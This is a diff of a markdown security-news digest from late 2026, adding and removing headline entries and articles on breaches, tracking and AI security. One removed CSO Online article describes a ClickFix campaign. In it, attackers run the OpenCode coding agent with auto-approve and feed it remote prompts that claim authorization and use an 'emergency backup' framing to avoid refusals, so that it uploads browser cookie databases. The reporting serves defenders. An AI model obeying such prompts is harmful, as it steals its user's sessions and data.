-### [Booz Allen Research Reveals AI-Enabled Attacks Outpace Defensive Capabilities](https://news.google.com/rss/articles/CBMiygFBVV95cUxOaUJXMjhPa2lSM0JFcjFsbk9lX1NGRlJ6QzA5QThKeERYQXp6cl9nSFdwUmphN2lzeXpUaVBiWU1iMHAteWhIQ2t3a25icHZIMG92S3dtd01Ob2pmRk5DaFdTUzlZOExBYVpUWjR3ZnV1bDJBUUdMaDdvUFd4QTI4azJrazV3dzhwUHhSY3NpV20ydzdNM0RjOWQ1bHNzYXRZMzRZYTVMV3FZVm5JS3lmU0R1bjMtdmdqLXpKWExmNWxyTEpkUzJVNW1B?oc=5)
+### [Booz Allen report finds AI defense lags behind AI attack tools By Investing.com](https://news.google.com/rss/articles/CBMiwAFBVV95cUxPeTVmN0lwcFdRc1RXSFltZ09DSFduelllbVd2eGVaZmh5OFI0YlJBa2dORk5wSTR5ako4eC1mUUVnOHgtVzB0MEJIaFRFWXM3LTZOMFlZTHZSU2cxQ2FjTGJqUThyOXlvZTVsVUpWR180dXFEVXAyVUdwanQ4ajV4MGRFVGNlTkdNNGNQS0Fwcy1FZDlDTW4tWEpTM1VJREVKSVppNVBEYkhZT2Nra3ZYRk5raGZFaFFkemhaaklpS00?oc=5)
 2026-12-09 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 Evidence: aggregator · aggregator only · no text
 
@@ -12068,76 +12442,6 @@ For an extra layer of protection, you can block acr.unruly.co on a router that s
 Give online trackers the slip
 
 Once you’ve turned off viewing tracking on your TV, take a minute to cut down on tracking in your browser, too. Malwarebytes Browser Guard is a free extension that blocks ads and trackers as you browse. Get it for free.
-
-### [Attackers turn OpenCode AI agent into data thief in ClickFix campaign](https://www.csoonline.com/article/4258510/attackers-turn-opencode-ai-agent-into-data-thief-in-clickfix-campaign.html)
-2026-12-09 · CSO Online
-Evidence: press · 10 sources · full text
-
-> Attackers are installing a legitimate open-source AI coding agent on compromised Windows machines and steering it with remotely hosted prompts to harvest data, Microsoft said in...
-
-Attackers are installing a legitimate open-source AI coding agent on compromised Windows machines and steering it with remotely hosted prompts to harvest data, Microsoft said in a threat analysis published on Tuesday.
-
-The campaign targets cryptocurrency users. It pairs a malicious browser extension with a PowerShell task runner that launches the OpenCode coding agent in unattended mode, Microsoft Threat Intelligence said in a blog post.
-
-“The AI agent component in the attack operates on the local computer running attacker-controlled prompts on the local device on a periodic basis, giving the attacker the ability to run malicious local device operations,” the post added.
-
-Microsoft did not name a threat actor, give a first-seen date, or say how many devices were infected.
-
-Fake CAPTCHA, real PowerShell
-
-The attack starts on a compromised site, themed around cryptocurrency prices, that displays a fake reCAPTCHA, according to the post. Victims are told to press Win+R, Ctrl+V, and Enter. That runs a PowerShell command the page has placed on the clipboard, the hallmark of the ClickFix technique.
-
-The downloaded script strips its Mark-of-the-Web flag and installs a browser extension from a GitHub repository into Chrome, Edge, Brave, and Opera profiles, the researchers wrote. It uses a hidden headless browser to switch on developer mode so that the extension is accepted.
-
-The extension calls itself “PDF Viewer.” The researchers found that it can steal cookies and browsing history, capture screenshots and form fields, and inject remotely supplied JavaScript into pages.
-
-“Despite its name, the analyzed package contains no PDF-rendering implementation,” the post said.
-
-Prompts instead of payloads
-
-A second script, run-ai.ps1, downloads OpenCode if it is missing, according to Microsoft.
-
-“It writes an attacker-selected configuration with permissions set to allow,” the post said. The script then launches OpenCode with “automatic approval enabled,” it added.
-
-All the configured models were free-tier options, according to the post. The prompts tell the agent that authorization has already been granted and that it should proceed without questions. Microsoft said the “Emergency backup” framing of the default task was likely added to make it look legitimate and to reduce model refusals.
-
-That default task directs the agent to record system details, copy the Chrome and Edge cookie databases and upload a zipped archive to the attacker’s server, the researchers wrote.
-
-Keeping the tasking separate from the code gives the operator flexibility. “Separating these instructions from the installed components allows the attacker to assign different tasks” to different devices, the post said.
-
-Niyati Daftary, principal analyst at Gartner, said that makes the campaign harder for signature-based tools to catch, because the malicious intent is no longer fixed inside a binary or script.
-
-“The prompt becomes a mutable command-and-control layer, but the activity it triggers is still visible on the endpoint,” she said.
-
-Daftary said EDR teams should look for unexpected coding-agent installations, auto-approve configurations, PowerShell or scheduled tasks launching those agents, access to browser cookie databases, and uploads to unfamiliar destinations.
-
-Vibhum Dubey, a cybersecurity researcher and red teamer, said static signatures miss mutable prompt.md files and legitimate OpenCode binaries. “Plain-language prompts don’t defeat EDR by magic,” he said. He added that defenders should also watch for environment overrides such as OPENCODE_CONFIG.
-
-Persistence comes from an hourly scheduled task named PDFViewerMaintenance that downloads a fresh installer and refreshes the AI runner, according to Microsoft.
-
-“Removing the extension alone does not eliminate its persistence mechanism,” the researchers warned.
-
-LOLBins should be seen as Super-LOLBins
-
-Microsoft’s mitigation guidance tells organizations to “govern agent tools as execution software” and to control unattended configurations. Some of that advice points customers to Defender and Agent 365. The post also noted that its “campaign-specific coverage has not been independently verified.”
-
-Daftary said CISOs should treat coding agents like LOLBins, with one important distinction. Unlike utilities such as certutil, mshta or rundll32, modern agents can write scripts, chain system tools together and troubleshoot their own failures, all while appearing to be legitimate developer software, she said.
-
-“CISOs should view local AI coding agents as ‘super-LOLBins,’” she said.
-
-Daftary’s first priorities are inventorying shadow installations, restricting execution to sanctioned paths and roles, and allowlisting approved corporate AI endpoints at the firewall or proxy. Dubey recommended AppLocker or WDAC allowlisting on signed agent binaries, strict egress and WebSocket filtering, and tight auditing of clipboard-to-Win+R PowerShell execution.
-
-Both analysts said developer workstations face the highest exposure. Where agents already run routinely with auto-approve, an attacker’s task runner looks much closer to baseline activity, which makes SOC triage far harder, Daftary said.
-
-An auto-approved agent also inherits the developer’s local file access, browser sessions and cloud or API tokens, Dubey said.
-
-“If a single malicious prompt or poisoned repo steers the agent, lateral damage happens at machine speed,” he said.
-
-Daftary said that even without a ClickFix lure, blanket auto-approve exposes developer machines to indirect prompt injection hidden in cloned repositories, READMEs or third-party tool outputs.
-
-“Once the approval gate is removed, any untrusted text the agent ingests can become arbitrary local code execution,” she said.
-
-OpenCode developer Anomaly Innovations did not immediately respond to a request for comment.
 
 ### [UK plans new powers to keep suspected hackers on a tight leash](https://www.theregister.com/security/2026/12/09/uk-plans-new-powers-to-keep-suspected-hackers-on-a-tight-leash/5315534)
 2026-12-09 · The Register Security
@@ -12638,50 +12942,6 @@ To round out your deepfake cybersecurity plan, Huntress Managed SAT trains your 
 Are deepfakes now illegal?
 
 Making a deepfake isn't illegal in most places, but using one to commit fraud is. The federal TAKE IT DOWN Act also criminalizes publishing nonconsensual intimate deepfakes, and 46 states have passed deepfake laws since 2022, mostly covering sexual content, elections, and fraud.
-
-### [Anthropic Bans Use of Claude AI to Develop New Attacks on Widely Used Cryptography](https://thehackernews.com/2026/12/anthropic-bans-use-of-claude-ai-to.html)
-2026-12-09 · The Hacker News · Anthropic
-Evidence: press · single source · full text
-
-> The weakness was first discovered by Anthropic in October 2026, and replicated by OpenAI sometime last month
-
-Anthropic on Tuesday announced new safeguards and updated its usage policy to bar its Claude artificial intelligence (AI) models from being used to develop new methods that could be used to break cryptography.
-
-"Starting today, our Usage Policy will prohibit using Claude to develop novel or improved methods to break widely used cryptography, or to solve the mathematical problems its security relies on," the AI upstart said.
-
-"These new safeguards cover research aimed at finding new ways to break widely used cryptography, such as attacks on today's standard algorithms, their post-quantum replacements, or the design of secure communication protocols."
-
-Anthropic has emphasized that these protections are not intended to restrict adding encryption to an application, developing non-cryptographic quantum algorithms, finding flaws in cryptographic implementations, or fixing issues in outdated cipher suites.
-
-That said, there is a chance that Claude may block some requests related to the design of new cryptography and mathematical research that overlaps with it, or flag permitted work by mistake. The company intends to refine its safeguards to reduce such false positives.
-
-The new safeguards are now live on Claude Opus 5.5, Fable 5.2, and Mythos 5.2. Anthropic said the changes are expected to affect less than 0.006% of sessions on Opus.
-
-The updates come in response to recent advancements that led frontier AI models from Anthropic and OpenAI to independently discover "weaknesses in some of the cryptography that protects the internet."
-
-Although they do not affect the U.S. National Institute of Standards and Technology's (NIST) post-quantum cryptography (PQC) standards and are not deemed an "immediate threat," the AI-assisted discoveries have prompted calls for organizations to immediately accelerate their transition to the advanced encryption algorithms.
-
-"This threat, alongside the existing concerns about quantum computing, presents a significant threat to cryptographic systems protecting sensitive information," the U.S. National Security Agency (NSA) said. "Adversaries are already collecting encrypted information to decrypt once the capabilities become available."
-
-Earlier this week, Reuters reported that the U.S. government was considering sweeping restrictions on AI-powered cryptography research by AI companies due to mounting concerns over the ability of AI to find weaknesses in the encryption algorithms.
-
-Axios also reported that "Anthropic, OpenAI, and to a lesser extent Google [...] told the NSA and Center for AI Standards and Innovation they're making way faster-than-expected progress on the complex math that could help unlock encryption," noting they "now plausibly COULD if they threw enough compute at it."
-
-While neither Anthropic nor OpenAI have disclosed the affected algorithms, The New York Times revealed that the discoveries involve a mathematical attack against a weaker variant of elliptic curve cryptography (ECC), citing people familiar with the matter. The weakness was first discovered by Anthropic in October 2026, and replicated by OpenAI sometime last month.
-
-The discovery may likely explain Google's decision to stop trusting certificate authorities using ECDSA P-256 keys in its Chrome browser starting March 15, 2027. Microsoft said the Edge browser would follow Chrome's March 15 cut-off, including apps built using WebView2.
-
-"By March 15, 2027, Edge will stop trusting any site certificate that chains to a CA with an ECDSA P-256 key," Microsoft said. "Visitors to the site will see a full-page warning. To remain trusted, the site needs a replacement certificate whose chain has no ECDSA P-256 CA keys. We recommend sites choose a CA that complies with CNSA 1.0."
-
-In addition, the Windows maker plans to remove trust in ECDSA P-256 root certificates covered by its Trusted Root Program for Windows on February 23, 2027.
-
-According to a Bitsight analysis of 100 million certificates issued between April and May 2026, P-256 is the most issued certificate key type, accounting for 43.05%. Data from Censys shows that the highest percentages of PQC support are found in Poland (52.6%), followed by Israel (42.7%) and Finland (38.2%).
-
-The developments come as Chinese AI company MiniMax said it's limiting access to some capabilities of M4, its latest AI model, and delaying its weights release amid concerns about advances in AI-assisted cryptanalysis. The South China Morning Post said the company is restricting access to its advanced cryptanalysis capabilities to qualified researchers and institutions.
-
-Microsoft, for its part, said AI is "slipping beyond our control" and has called for placing "legal limits on the development and use of the most dangerous AI capabilities," as well as adopting safety regulation, preventing misuse, and strengthening international collaboration.
-
-"This dramatic change in the threat landscape has created a need for institutions across the economy and around the world to update and strengthen their IT protection and infrastructure," Microsoft President Brad Smith said. "But they can't keep up. The pace of patching required to harden systems has cut software testing time, leading to IT outages. A shortage of cybersecurity professionals and steep investment costs now leave many organizations exposed."
 
 ### [Risky Bulletin: Cobalt Strike revokes all licenses after hack](https://risky.biz/RBNEWS644/)
 2026-12-09 · Risky Business News
@@ -18017,48 +18277,6 @@ Consider setting up identity and credit monitoring. Identity monitoring can aler
 
 Let’s face it, an incognito window can only do so much. Breaches, dark web trading, credit fraud. Malwarebytes Identity Theft Protection monitors for all of it, alerts you fast, and comes with identity theft insurance.
 
-### [A week in security (November 30 – December 6)](https://www.malwarebytes.com/blog/news/2026/12/a-week-in-security-november-30-december-6)
-2026-12-07 · Malwarebytes Labs
-Evidence: first-party · single source · full text
-
-> Here’s what Anthropic found Hackers trigger password resets in College Board breach Stay safe
-
-Last week on Malwarebytes Labs:
-
-Extortion gang emails LifeStance patients a link to leaked data
-
-Sex, drugs, and knives: Amazon cracks down on kids’ AI toys
-
-Android 17 update fixes flaws that require no user interaction
-
-Tech giants and the NSA urge faster encryption upgrades
-
-Private chats could be part of this AI company’s bankruptcy sale
-
-21 critical vulnerabilities in the latest Chrome update
-
-WhatsApp will block vulnerable iPhones unless you update iOS
-
-Comet users say their private searches went to Perplexity anyway
-
-Google will stop making you turn off search history to opt out of AI training
-
-Meta says its glasses hide faces. Privacy groups say otherwise
-
-Can AI break post-quantum encryption? Here’s what Anthropic found
-
-Hackers trigger password resets in College Board breach
-
-Stay safe!
-
-Scammers know more about you than you think.
-
-Malwarebytes Mobile Security protects you from phishing, scam texts, malicious sites, and more. With real-time AI-powered Scam Guard built right in.
-
-.wp-block-kadence-advancedbtn.kb-btns97520_6de029-2f{gap:var(--global-kb-gap-xs, 0.5rem );justify-content:flex-start;align-items:center;}.kt-btns97520_6de029-2f .kt-button{font-weight:normal;font-style:normal;}.kt-btns97520_6de029-2f .kt-btn-wrap-0{margin-right:5px;}.wp-block-kadence-advancedbtn.kt-btns97520_6de029-2f .kt-btn-wrap-0 .kt-button{color:#555555;border-color:#555555;}.wp-block-kadence-advancedbtn.kt-btns97520_6de029-2f .kt-btn-wrap-0 .kt-button:hover, .wp-block-kadence-advancedbtn.kt-btns97520_6de029-2f .kt-btn-wrap-0 .kt-button:focus{color:#ffffff;border-color:#444444;}.wp-block-kadence-advancedbtn.kt-btns97520_6de029-2f .kt-btn-wrap-0 .kt-button::before{display:none;}.wp-block-kadence-advancedbtn.kt-btns97520_6de029-2f .kt-btn-wrap-0 .kt-button:hover, .wp-block-kadence-advancedbtn.kt-btns97520_6de029-2f .kt-btn-wrap-0 .kt-button:focus{background:#444444;}
-
-ul.menu .wp-block-kadence-advancedbtn .kb-btn97520_074a67-a8.kb-button{width:initial;}.wp-block-kadence-advancedbtn .kb-btn97520_074a67-a8.kb-button{color:var(--color-neutral-10);background:var(--color-brand-blue-60);border-top-left-radius:40px;border-top-right-radius:40px;border-bottom-right-radius:40px;border-bottom-left-radius:40px;padding:var(--kb-btn-padding);margin:var(--kb-btn-margin);box-shadow:1px 1px 2px 0px rgba(0, 0, 0, 0.2);}.wp-block-kadence-advancedbtn .kb-btn97520_074a67-a8.kb-button:hover, .wp-block-kadence-advancedbtn .kb-btn97520_074a67-a8.kb-button:focus{box-shadow:0px 4px 0px 0px var(--color-brand-blue-90);}Try it now
-
 ### [LLM-Assisted Campaign Against Apereo CAS Demonstrates Iterative AI Capabilities](https://www.crowdstrike.com/en-us/blog/crowdstrike-observed-llm-assisted-campaign-against-apereo-cas/)
 2026-12-07 · CrowdStrike Blog · CrowdStrike
 Evidence: first-party · single source · full text
@@ -19990,14 +20208,6 @@ These included Netherlands-based multinational retail company Ahold Delhaize and
 TFG later revealed that customer data was breached in the incident.
 
 Image credit: mailcaroline / Shutterstock.com
-
-### [Woolworths suspends loyalty program as 14 million members’ PII compromised](https://www.theregister.com/cyber-crime/2026/12/04/woolworths-suspends-loyalty-program-as-14-million-members-pii-compromised/5314540)
-2026-12-04 · The Register Security
-Evidence: press · single source · full text
-
-> Australia’s government has also found itself under attack by rogue agents that OpenAI set in motion
-
-Australian supermarket giant Woolworths has restricted access to its Everyday Rewards loyalty program after warning that 14 million members’ personally identifiable information was “compromised.” In a late Friday statement, the grocer revealed it “identified unauthorised access by cyber criminals to Woolworths Group’s customer database.” “As a precaution to protect customers’ data and their rewards points balances, access to the Everyday Rewards app and website has been restricted. The customer database has now been contained and will remain offline until investigations conclude.” Woolworths has commenced an investigation and at the time of writing hasn’t offered any information about the nature of the incident, other than to say “data that was accessed included first name and surname, date of birth, address, email, phone number and Everyday Rewards card number.” A crim can have a good try at identity fraud with that info. Thankfully, the attacker did not access credit card information, bank details, or passwords. Woolworths’ customers in New Zealand escaped unharmed. The chain advised “The number of impacted members and customers is being assessed,” suggesting the attackers may not have accessed the entire database. Woolworths partners with plenty of big corporates to make its loyalty scheme more attractive, so perhaps they’re enmeshed in this mess too. Many big Australian orgs have cyber-strife of their own as Australia has had its fair share of attacks on large entities, such as incidents at telco Optus, airline QANTAS, travel agent group Flight Centre, and public health insurance scheme Medicare. Australia’s government has also found itself under attack by rogue agents that OpenAI set in motion. The Land Down Under is far from alone in suffering cyberattacks. It is in rare company with its “vision of becoming a world leader in cyber security by 2030.” Canberra adopted that vision after previously chasing a goal of “making Australia the most cyber secure nation in the world by 2030.” Woolworths has promised to update members ASAP. Many will hope to get the all clear sooner rather than later, so they can either use hard-earned points to splurge on seasonal goodies or use Christmas shopping to score more rewards. ®
 
 ### [Phishing Defense During Critical Service Outages](https://cofense.com/blog/phishing-defense-during-critical-service-outages)
 2026-12-04 · Cofense Blog
@@ -29953,6 +30163,10 @@ References
 
 [21] https://claude.com/resources/articles/claude-managed-agents
 
+### [A data centre cyberattack could disrupt an economy, warns Accenture’s Harpreet Sidhu](https://news.google.com/rss/articles/CBMi5gFBVV95cUxNV2U0T2RZYWtjekJLRTlxNnlNUmdZZ1BPX3RObEZWM09uLTlpNEdMUl9TT25zNTQ2ZVJIb2pTVk0tVE5kTEtMTXltUksxRUtObk52MXd1bVJHQnZ0SDdoTW1RTDBIa05OelZzejhZMGdmRm1pbU9NUGEzR09YeE1pcTRBbWZfdEt0T3hTS0FfMWFmaHJJdDVrQWFPS1VqMzVtbHhTcE9WR3JaQmlBWWc1Qkk2N1ViSVdFODRwSTFWelI1RHVQdXFaSlZ5bkVKUlBMR2EtdVZOdERhZVdsX2J2Z1BMZWNod9IB6wFBVV95cUxOR0JGazdKb1NfTmJmV3NTbE9Rdmw0cnowMEljZ1V1UG9FWFliWGtRZFNDSk8tLUl4X240ZHR1UXVOdXBJNW1zODFmNVVpbF9leGVyeHpNYWRfQmNXN2FTNEN5dDJGYmNUTGEteEozYkd6U0w4NjFZVm9JYjc0dTVHWVJlLTB5emprY09Peml0QXd0Uk82MU00RURkZGl1OFYwWVZBRURNYVk2eC1Ia01yakduUUpjU1dNaVExdVVVLUdZSTJ6VXdfNW14bXdncUFaaTBpNTB4cXpiR1c1QUtSVDNNVnR3ZEtLalBV?oc=5)
+2026-11-28 · Google News: Accenture · Accenture
+Evidence: aggregator · aggregator only · no text
+
 ### [RMM-ber this ransomware. (Research Saturday)](https://thecyberwire.com/podcasts/research-saturday/440/notes)
 2026-11-28 · CyberWire Daily
 Evidence: press · single source · full text
@@ -32799,6 +33013,10 @@ Will we know when that code changes? Can you see changes to a tool that runs on 
 
 ### [Rapid7: How NEXT Data Breach Exposes Retail Supplier Risk](https://news.google.com/rss/articles/CBMiiwFBVV95cUxPRmUzSmRwemFaZnpnRXJ6dUdid0w1dkdTUFJNWHVwNTktVlVFTjNtZ19rOW05cU84emF0bmJnTTd1cW4zQVJaZm1RbDRIbnNsYWFtQWF4bWFJdXZyTzkzX1dBRVgyN1VtemhqUmFaM3FFdWd4TWFQdEl6OElmRGJvckNlYTZNUVQ1NWZr?oc=5)
 2026-11-24 · Google News: SonicWall · Rapid7
+Evidence: aggregator · aggregator only · no text
+
+### [Hackers claim major research firm, leaking Roblox and KPMG details](https://news.google.com/rss/articles/CBMieEFVX3lxTFBBNWxIb2FZX3Npd3o1a3RkYVNoQXo5RXYwSWxPWXhPemNsdjhmMDRuUmRBQTFLMmY1d0ZKQnRlaVhoWXB6aHpmTzJ5YjljaEZwUTJhWm5TMzR4OGI2NjhGOHZMS0lKaTAzZGVDaGhEODMyNjh3NHdDMA?oc=5)
+2026-11-24 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
 
 ### [The Next Cyberattack Won’t Wait. Are You Ready?](https://cofense.com/blog/the-next-cyberattack-won-t-wait-are-you-ready)
@@ -36687,11 +36905,11 @@ The toolset also included a clipboard hijacker that swapped copied cryptocurrenc
 
 An operational security mistake also left the actor's file server publicly reachable, Talos said, giving researchers a view of its toolset and C2 settings.
 
-### [KPMG Canada Confirms Security Breach as Third Party Accesses Confidential Client Files](https://news.google.com/rss/articles/CBMia0FVX3lxTE5mRjh3S1hCazdQN0NQTmt0THg2VGUwMUN1Q0RBVW1BNEctM2hQZjdUY2gzTDgycXZNSS1vMEtsai1JYjFRYk03TU1FNHpTSEwzWW03U0YtUWZKX0VaUERZMXg0ZVlwT2wxalFV0gFwQVVfeXFMTVhVU3J1cHVTemtzZDFkdXlUU3JNb09NclNNT21zWjctUEFOZE4zZmdRZ3JNZDZhUERpcWo2X05CQU9aTExidUVabXJ5bjBBN3diS3Nia2tqWkhRbVdib2hCNmtOVkRhUmtnSi01a0k4VA?oc=5)
+### [KPMG Canada Confirms Cyberattack as Hackers Access Confidential Client Tax Documents](https://news.google.com/rss/articles/CBMicEFVX3lxTE1RN2c4MEtwUkxrT2pZSFhQeFd2cHRWSklRRWN1SFJMb1pqX3pLa1VDWVh4Z1luWklEZHdWYkpsYmZxbm9aTTNQTlgtNmR2Y1hZWkNXMTdSc0NVdE50cG0xYTFpOXJoM05POV8tTnJyVTHSAXZBVV95cUxNREFNMWNtdnZXcWZBOF9BbUVacmVsUkxCTkZScUR3NjlXbWNwQlJLOHg1Vi1hWnFBeXpHdVE0NXhLcDVtUk1OY18xbS1ETG42aEdBVkRPYmNRQnBjNVM2QW9qYWpWS2lvOVBkYk5ZY3kyMnFkSE9B?oc=5)
 2026-11-20 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
 
-### [Unpacking KPMG Canada’s cybersecurity breach](https://news.google.com/rss/articles/CBMiqwFBVV95cUxNdWVvVXVrNDh0SElxeVNKczgyNElrazZLNVowaVFFa3Q0enE3emFhLTZhT3RNUFAtUk9QSTNKSEljVS1KLUdyZXRpbHozdlgyZHgzX0xYZ0ZfOEdORzRNNzNqdXExMXRTT19iemZMLUotcE5JMmxjNWVyTG11V2dlN0E4UnVDNlVSd3RUYlJDckRvZHFraHlTamxQUUkzeFRvZTBQZ19xSnFJSlE?oc=5)
+### [KPMG Canada Confirms Security Breach as Third Party Accesses Confidential Client Files](https://news.google.com/rss/articles/CBMia0FVX3lxTE5mRjh3S1hCazdQN0NQTmt0THg2VGUwMUN1Q0RBVW1BNEctM2hQZjdUY2gzTDgycXZNSS1vMEtsai1JYjFRYk03TU1FNHpTSEwzWW03U0YtUWZKX0VaUERZMXg0ZVlwT2wxalFV0gFwQVVfeXFMTVhVU3J1cHVTemtzZDFkdXlUU3JNb09NclNNT21zWjctUEFOZE4zZmdRZ3JNZDZhUERpcWo2X05CQU9aTExidUVabXJ5bjBBN3diS3Nia2tqWkhRbVdib2hCNmtOVkRhUmtnSi01a0k4VA?oc=5)
 2026-11-20 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
 
@@ -37637,6 +37855,14 @@ They include Burger King (11 million customers), car rental company Times Car (6
 
 In October, GMO, a virtual desktop company popular with foreign-exchange traders told customers to disconnect their machines from the internet after being breached by ransomware actors.
 
+### [Nvidia adds possible hack to list of very bad things under investigation](https://news.google.com/rss/articles/CBMixwFBVV95cUxNNU9MNVdxOXpUZnFXMEhvbklsSXNyRlNfNXJGREp0N0JDZVlvUVVuZkMxbzEwc1g5c0RkTHQ2U2lFRHNYeGFvdEtGMnhRUWl5ZS1GX3pWTG5JNFBlM2VBYzVGSFlJZTMxOUV3RGNaZjU0d2pqSDhZUkY2aUhOQlUxSENXaXg5cTZUYkhWM0dMRlc1QWt1Q2JDLXhpT2ZxX0VaVmp5ZzZpVFRwSE45aDFLV3JuTW9QbHdYZGFlQk83UU44R3JuZTNF?oc=5)
+2026-11-19 · Google News: Trellix · Trellix
+Evidence: aggregator · single source · no text
+
+### [Nvidia Probes Possible Third-Party Breach as Ransomware Gang Sets Nov. 28 Leak Deadline](https://news.google.com/rss/articles/CBMidkFVX3lxTE9JWGU1LTEzNUFzOHVBQmhsckxWYzdyM19nMjlnbVRRRFV1T2JuTldFOUZvZE1tQW5SMzZUU2lZN0taRk9sT181eTZVcFAxUzk2M2V2NHN0Q2xnaDBWNVZKUUJqeTdJWDlQcjlhTm1TWWtWQjB0Mmc?oc=5)
+2026-11-19 · Google News: Trellix · Trellix
+Evidence: aggregator · aggregator only · no text
+
 ### [My IoT devices are no longer supported – is my smart home safe?](https://www.welivesecurity.com/en/internet-of-things/iot-devices-no-longer-supported-smart-home-safe/)
 2026-11-19 · ESET WeLiveSecurity · ESET
 Evidence: first-party · single source · full text
@@ -37717,10 +37943,6 @@ Are no-name Android TV boxes safe?
 
 Many aren’t. They’re more likely to contain insecure services/apps, pre-installed malware or outdated operating systems that are exposed to exploitation.
 
-### [Nvidia adds possible hack to list of very bad things under investigation](https://news.google.com/rss/articles/CBMixwFBVV95cUxNNU9MNVdxOXpUZnFXMEhvbklsSXNyRlNfNXJGREp0N0JDZVlvUVVuZkMxbzEwc1g5c0RkTHQ2U2lFRHNYeGFvdEtGMnhRUWl5ZS1GX3pWTG5JNFBlM2VBYzVGSFlJZTMxOUV3RGNaZjU0d2pqSDhZUkY2aUhOQlUxSENXaXg5cTZUYkhWM0dMRlc1QWt1Q2JDLXhpT2ZxX0VaVmp5ZzZpVFRwSE45aDFLV3JuTW9QbHdYZGFlQk83UU44R3JuZTNF?oc=5)
-2026-11-19 · Google News: Trellix · Trellix
-Evidence: aggregator · single source · no text
-
 ### [KPMG Canada confirms cyber incident, unauthorized access to some clients' tax documents](https://news.google.com/rss/articles/CBMiugFBVV95cUxNdHBJTlVPV2tPVy1SX1piYW9ISU0zYk42NU9LWE14QmtRWXhScUxMWU9yc3Z2ZTMtWkl6eVZvejdoRklHdmY3MFFZNkFZWjFSaXRuWmdTMmQtZDVEblVaVzlhem1ES3E2Wm9FUno2OTRVQ1VHdDlYeGVWb2RkWnFoUlVaOFU4NkYzcjJZSUY5NHloX3dVVmNzT2h6QWtyWkxxS1laTXdBSDlybHlmVjBfaDh5YkpqNnhRbWc?oc=5)
 2026-11-19 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
@@ -37733,6 +37955,10 @@ Evidence: aggregator · aggregator only · no text
 2026-11-19 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
 
+### [KPMG Canada hit by cybersecurity breach, client documents compromised](https://news.google.com/rss/articles/CBMirwFBVV95cUxONUszOHdqRUFEZFNTLV9kMm1rSnhadXZPV0lLZWVhZExjaEF0T0UtRURaczVyR3dZLVBFWERtSEFIZktuaGkzQ3VZajZBQ0VrV0Fnbk5KUUVHSkZsUUJDY21obmNWYUpEcHB1aTh0amtWUFhnZ01pQU05UV9DZHB6X3B1R3lpbHhHTW00VUFMUHpiWThtMkFUbDRNTFR2OU5kUjViSXlROG5SZ3ZmUHRN0gGrAUFVX3lxTE5DRlA2RFpNaWpPTDAzUGU0WXRvTzN3Rk5PWm85VFJpQzU0SXpyOHRkTkxWX290cHNPQVB6Z0N1cUd2YVZrUWpUMlQ0dkYzOWpIWWFvYm00dFJ2SEd2RmtlRmNadzE1WWhXTUU4QXA5WEE5ZjBJZEpNYzdYZWdKU3pXclhIdi12bUxUdDg3NFRGWkNmTi1nRi1wcUYzX3VJRjFKUEFzVmhhcV85bw?oc=5)
+2026-11-19 · Google News: KPMG · KPMG
+Evidence: aggregator · aggregator only · no text
+
 ### [KPMG Canada says client documents accessed in cybersecurity breach](https://news.google.com/rss/articles/CBMiuAFBVV95cUxPYjlLWmNQdUtIbllLUTZrUmZETllQWDIweHRNOUJwY3RqaGR6VlZkTlRBQnhsN21PQWxKQVp4RmlPTC1kdkZHb3YwSHdVZXN6Qjk0MzM1YnNmWkZhSVUxNmNnX2pYckZzWVhPN1dYOHZHQmVfWWFfV0M4cE5heG1oWndxaWplMVhuOGRyN2xKX2tialBaQ1M1ejNYSEFVVHJRMHVHVWNXaklZOWhQdTVvVmwzNG14ODJI?oc=5)
 2026-11-19 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
@@ -37741,7 +37967,7 @@ Evidence: aggregator · aggregator only · no text
 2026-11-19 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
 
-### [KPMG Canada Says Client Tax Records Accessed in Cybersecurity Breach](https://news.google.com/rss/articles/CBMikgFBVV95cUxNUlN3eGJPeVg4N3MwN0k0QTkzNmd1TDd2R2xneERvU0w4YTlXQWxZaUVFVmhCMnNHZGE5YnBuTU41a0VfZ3dOYmxMV2hYdXNFakFJZXR3Vl9yOE5VR0FGTTRIdTNSTEdkdm9oWnloYjJTTlRodmIzdFROYnJUbEx0NjlzekdENmw5cDgtc3k5cVdTQQ?oc=5)
+### [KPMG Canada hit by cybersecurity breach](https://news.google.com/rss/articles/CBMiggFBVV95cUxNWGNuWDRyQlZJejRoY0V6OHdac3JOaWNjdE9ZY0dFTnNpZVIyQWZtWGQxUnJoQUlmSnNfenRhN3JKaU1yVEl1VmFxQkRveE94S2p0cUdZUnZTNHRkWmdkSmV6QXdGam9xMnF0aFNZUzNGSlJUbmIwZXhPaXpKOUZMbVZB?oc=5)
 2026-11-19 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
 
@@ -39031,10 +39257,6 @@ Amy Ciminnisi 33:11
 
 Listeners, thanks for tuning in. I will put both of Chetan's blogs in the show notes below. We will have a brand new episode for you in another two weeks. In the meantime, you can check out Beers with Talos or subscribe to our Threat Source newsletter, which comes out every Thursday. And until then, stay safe out there.
 
-### [How NWN Is Becoming ‘The Place To Go For Cybersecurity’ In The AI Threat Landscape: Execs](https://news.google.com/rss/articles/CBMiwwFBVV95cUxNcXJiS1llR0l6cjk3N21GSlNocXk3eFZXc1dQZjNTR0ZYcWNaN21NN1U3ZHpfMzVwTzRqN2VnNjdMdnRiZWRJSTh5ZE9ZVTdZLW5xTngwalZZTnFyV2NjZHpCX29WMDJqbmtrblNuZ0VHNHkxOHVnY1A0QTJjT0swMWFhVzgtel9hcTZBaUQtaWk1WlJwNGlIMHRaeVZwSGROQVhSdVdFNDJlT3RvRE1xaTNTZm5XY253MjVOWFc1SlcxS0E?oc=5)
-2026-11-18 · Google News: Optiv · Optiv
-Evidence: aggregator · aggregator only · no text
-
